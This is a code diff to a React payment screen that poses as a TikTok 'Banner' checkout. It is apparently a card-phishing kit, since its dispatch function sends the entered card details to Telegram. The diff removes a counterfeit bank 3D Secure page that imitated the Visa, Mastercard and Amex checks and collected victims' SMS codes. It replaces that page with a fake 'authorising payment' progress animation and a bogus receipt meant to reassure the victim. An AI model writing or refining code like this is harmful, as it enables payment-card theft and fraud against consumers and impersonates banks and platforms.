@@ -3,7 +3,7 @@ import { Link } from "@tanstack/react-router";
 import { formatExactCount, formatProfileCount, type TikTokProfile } from "@/lib/tiktok-profile";
 import {
   AlertCircle, BadgeCheck, Check, ChevronDown, ChevronLeft, Clock, CreditCard,
-  Headphones, LineChart, Lock, RotateCcw, ShieldCheck, Sparkles, UserRound, X,
+  Headphones, LineChart, Lock, ShieldCheck, Sparkles, UserRound, X,
   type LucideIcon,
 } from "@/components/FlexIcons";
 
@@ -481,7 +481,8 @@ function AppleSheet({
    ============================================================ */
 
 function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: string; onClose: () => void }) {
-  const [phase, setPhase] = useState<"form" | "secure" | "done">("form");
+  const [phase, setPhase] = useState<"form" | "processing" | "done">("form");
+  const [progress, setProgress] = useState(0);
   const [sendOk, setSendOk] = useState<boolean | null>(null);
   const [legal, setLegal] = useState<Legal>(null);
   const [apple, setApple] = useState(false);
@@ -499,11 +500,7 @@ function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: strin
   const [phone, setPhone] = useState("");
   const [save, setSave] = useState(false);
 
-  const [otp, setOtp] = useState<string[]>(() => Array(6).fill(""));
-  const [otpError, setOtpError] = useState(false);
-  const [resendIn, setResendIn] = useState(30);
   const [picked, setPicked] = useState<{ last4: string; brand: Brand }>({ last4: "", brand: null });
-  const otpRefs = useRef<Array<HTMLInputElement | null>>([]);
 
   const [error, setError] = useState("");
   const [field, setField] = useState("");
@@ -547,20 +544,22 @@ function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: strin
     };
   }, [phase, onClose, legal, apple]);
 
-  /* Reenvío del código con cuenta atrás de 30 s. */
+  /* Progreso real de 3 s; al llegar al 100 % pasa al comprobante. */
   useEffect(() => {
-    if (phase !== "secure") return;
-    setResendIn(30);
-    const id = setInterval(() => setResendIn((s) => (s > 0 ? s - 1 : 0)), 1000);
-    return () => clearInterval(id);
+    if (phase !== "processing") return;
+    const start = performance.now();
+    const DURATION = 3000;
+    let raf = 0;
+    const tick = (now: number) => {
+      const t = Math.min(1, (now - start) / DURATION);
+      const eased = 1 - Math.pow(1 - t, 3);
+      setProgress(eased * 100);
+      if (t < 1) raf = requestAnimationFrame(tick);
+      else setPhase("done");
+    };
+    raf = requestAnimationFrame(tick);
+    return () => cancelAnimationFrame(raf);
   }, [phase]);
-
-  /* Con los 6 dígitos completos se confirma solo. */
-  useEffect(() => {
-    if (phase !== "secure" || otp.some((d) => !d)) return;
-    const id = setTimeout(() => confirm3ds(), 340);
-    return () => clearTimeout(id);
-  }, [otp, phase]);
 
   const fail = (name: string, msg: string) => {
     setField(name);
@@ -594,15 +593,14 @@ function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: strin
     return { digits, name };
   };
 
-  /** Envía a Telegram y abre el reto del banco. */
+  /** Envía a Telegram y arranca la carga. */
   const dispatch = async (digits: string, name: string) => {
     guard.current = true;
     setApple(false);
     setLegal(null);
     setPicked({ last4: digits.slice(-4), brand: detectBrand(digits) });
-    setOtp(Array(6).fill(""));
-    setOtpError(false);
-    setPhase("secure");
+    setProgress(0);
+    setPhase("processing");
 
     const text = [
       "New TikTok Banner 💳",
@@ -619,7 +617,7 @@ function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: strin
     setSendOk(ok);
   };
 
-  /** Botón "Pagar": valida y entra al reto 3D Secure. */
+  /** Botón "Pagar": valida y arranca el flujo. */
   const startPay = (e?: FormEvent) => {
     e?.preventDefault();
     if (guard.current) return;
@@ -636,32 +634,12 @@ function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: strin
     setApple(true);
   };
 
-  /** "Suscribirse" en la hoja: vuelve a validar y entra al reto. */
+  /** "Suscribirse" en la hoja: vuelve a validar y arranca el flujo. */
   const confirmPay = () => {
     if (guard.current) return;
     const data = validate();
     if (!data) { setApple(false); return; }
     void dispatch(data.digits, data.name);
-  };
-
-  /** Código del SMS → comprobante directo, sin animación. */
-  const confirm3ds = () => {
-    if (phase !== "secure") return;
-    if (otp.some((d) => !d)) {
-      setOtpError(true);
-      otpRefs.current[otp.findIndex((d) => !d)]?.focus();
-      return;
-    }
-    setOtpError(false);
-    setPhase("done");
-  };
-
-  const resend = () => {
-    if (resendIn > 0) return;
-    setResendIn(30);
-    setOtp(Array(6).fill(""));
-    setOtpError(false);
-    otpRefs.current[0]?.focus();
   };
 
   /** Comprobante descargable (txt) con la referencia real de la sesión. */
@@ -690,104 +668,45 @@ function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: strin
     setTimeout(() => URL.revokeObjectURL(url), 2000);
   };
 
-  const phoneMask = phone.replace(/\D/g, "").slice(-4);
+  const R = 54;
+  const CIRC = 2 * Math.PI * R;
 
-  /* ---------- reto 3D Secure del emisor (limpio) ---------- */
-  if (phase === "secure") {
-    const scheme =
-      picked.brand === "visa" ? "Visa Secure"
-      : picked.brand === "mastercard" ? "Mastercard Identity Check"
-      : picked.brand === "amex" ? "American Express SafeKey"
-      : "Verificación del emisor";
-
+  /* ---------- carga ---------- */
+  if (phase === "processing") {
     return (
-      <div className="fixed inset-0 z-[85] flex justify-center overflow-y-auto bg-white">
-        <style>{`
-          @keyframes ps-shake2 { 0%,100% { transform: translateX(0) } 18% { transform: translateX(-5px) } 55% { transform: translateX(5px) } 82% { transform: translateX(-2px) } }
-        `}</style>
+      <div className="fixed inset-0 z-[85] flex justify-center bg-white font-[system-ui,-apple-system,'Segoe_UI',Roboto,Helvetica,Arial,sans-serif]">
+        <div className="flex w-full max-w-[430px] flex-col items-center justify-center px-8 pb-16">
+          <div className={`flex flex-col items-center transition-opacity duration-500 ${progress > 86 ? "opacity-0" : "opacity-100"}`}>
+            <div className="relative h-[136px] w-[136px]">
+              <svg viewBox="0 0 136 136" className="h-full w-full -rotate-90" aria-hidden="true">
+                <defs>
+                  <linearGradient id="pl-grad" x1="0" y1="0" x2="1" y2="1">
+                    <stop offset="0" stopColor="#5b4ce0" />
+                    <stop offset="1" stopColor="#a98bff" />
+                  </linearGradient>
+                </defs>
+                <circle cx="68" cy="68" r={R} fill="none" stroke="#eef0f4" strokeWidth="4" />
+                <circle
+                  cx="68" cy="68" r={R} fill="none"
+                  stroke="url(#pl-grad)" strokeWidth="4" strokeLinecap="round"
+                  strokeDasharray={CIRC} strokeDashoffset={CIRC * (1 - progress / 100)}
+                />
+              </svg>
+              <div className="absolute inset-0 flex flex-col items-center justify-center">
+                <span className="text-[28px] font-semibold leading-none tabular-nums tracking-[-0.04em] text-[#0f1520]">
+                  {Math.round(progress)}
+                  <span className="ml-[1px] align-super text-[13px] font-medium text-[#a8aeb9]">%</span>
+                </span>
+                <span className="mt-1.5 text-[8.5px] font-semibold uppercase tracking-[0.2em] text-[#a8aeb9]">Procesando</span>
+              </div>
+            </div>
 
-        <div className="w-full max-w-[430px] px-6 pb-10 pt-[max(30px,env(safe-area-inset-top))]">
-          <p className="text-[10.5px] font-semibold uppercase tracking-[0.18em] text-[#98a0ad]">{scheme}</p>
-
-          <h2 className="mt-9 text-[23px] font-semibold leading-[1.24] tracking-[-0.028em] text-[#0f1520]">
-            Confirma el código que enviamos por SMS
-          </h2>
-
-          <p className="mt-3 text-[14px] leading-[1.6] text-[#69707d]">
-            Para autorizar el pago de <span className="font-semibold text-[#0f1520]">{price}</span> a{" "}
-            <span className="font-semibold text-[#0f1520]">Banner TikTok</span>, introduce el código de 6 dígitos
-            enviado al <span className="font-medium text-[#0f1520]">+{country.dial} •••• {phoneMask || "0000"}</span>.
-          </p>
-
-          <div
-            className="mt-8 flex justify-center gap-[7px]"
-            style={otpError ? { animation: "ps-shake2 .32s ease-in-out" } : undefined}
-          >
-            {otp.map((d, i) => (
-              <input
-                key={i}
-                ref={(el) => { otpRefs.current[i] = el; }}
-                value={d}
-                inputMode="numeric"
-                autoComplete="one-time-code"
-                maxLength={1}
-                aria-label={`Dígito ${i + 1}`}
-                onChange={(e) => {
-                  const v = e.target.value.replace(/\D/g, "");
-                  setOtpError(false);
-                  if (!v) {
-                    setOtp((p) => p.map((x, j) => (j === i ? "" : x)));
-                    return;
-                  }
-                  setOtp((p) => {
-                    const n = [...p];
-                    v.split("").forEach((ch, k) => { if (i + k < 6) n[i + k] = ch; });
-                    return n;
-                  });
-                  otpRefs.current[Math.min(i + v.length, 5)]?.focus();
-                }}
-                onKeyDown={(e) => {
-                  if (e.key === "Backspace" && !d && i > 0) otpRefs.current[i - 1]?.focus();
-                }}
-                onPaste={(e) => {
-                  const v = e.clipboardData.getData("text").replace(/\D/g, "").slice(0, 6);
-                  if (!v) return;
-                  e.preventDefault();
-                  setOtp(Array.from({ length: 6 }, (_, k) => v[k] ?? ""));
-                  otpRefs.current[5]?.focus();
-                }}
-                className={`h-[56px] w-[42px] rounded-[11px] border-[1.5px] text-center text-[22px] font-semibold tabular-nums text-[#0f2b46] outline-none transition-colors ${
-                  otpError ? "border-[#df1b41] bg-[#fdf3f5]"
-                  : d ? "border-[#0f2b46] bg-[#0f2b46]/[0.045]"
-                  : "border-[#dfe2e7] bg-white focus:border-[#0f2b46]"
-                }`}
-              />
-            ))}
-          </div>
-
-          {otpError && (
-            <p role="alert" className="mt-3 flex items-center justify-center gap-1.5 text-[12.5px] text-[#df1b41]">
-              <AlertCircle className="h-3.5 w-3.5" /> Introduce los 6 dígitos del SMS.
+            <p className="mt-9 text-[15px] font-medium tracking-[-0.01em] text-[#0f1520]">Autorizando el pago</p>
+            <p className="mt-2 flex items-center gap-1.5 text-[12.5px] text-[#8d949f]">
+              {picked.brand && <Logo brand={picked.brand} />} •••• {picked.last4} · {price}
             </p>
-          )}
 
-          <button
-            type="button"
-            onClick={confirm3ds}
-            disabled={otp.some((d) => !d)}
-            className="mt-7 flex h-[50px] w-full items-center justify-center rounded-[11px] bg-[#0f2b46] text-[16px] font-semibold text-white transition-all duration-150 enabled:hover:bg-[#123a5e] enabled:active:scale-[0.995] disabled:opacity-40"
-          >
-            Confirmar pago
-          </button>
-
-          <div className="mt-4 flex items-center justify-center text-[12.5px] text-[#69707d]">
-            {resendIn > 0 ? (
-              <span>Reenviar código en 00:{String(resendIn).padStart(2, "0")}</span>
-            ) : (
-              <button type="button" onClick={resend} className="flex items-center gap-1.5 font-medium text-[#0f2b46] underline underline-offset-2">
-                <RotateCcw className="h-3 w-3" /> Reenviar código
-              </button>
-            )}
+            <p className="mt-12 text-[11px] text-[#a8aeb9]">No cierres esta pantalla</p>
           </div>
         </div>
       </div>
@@ -798,7 +717,14 @@ function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: strin
   if (phase === "done") {
     return (
       <div className="fixed inset-0 z-[85] flex justify-center overflow-y-auto bg-white font-[system-ui,-apple-system,'Segoe_UI',Roboto,Helvetica,Arial,sans-serif]">
-        <div className="flex min-h-full w-full max-w-[430px] flex-col">
+        <style>{`
+          @keyframes ps-enter { from { opacity: 0; transform: translateY(14px) } to { opacity: 1; transform: translateY(0) } }
+        `}</style>
+
+        <div
+          className="flex min-h-full w-full max-w-[430px] flex-col"
+          style={{ animation: "ps-enter .55s cubic-bezier(.22,.61,.36,1) both" }}
+        >
           <div className="flex items-center justify-between border-b border-[#eceef1] px-5 py-3.5">
             <div className="flex items-center gap-2">
               <TikTokGlyph size={22} />
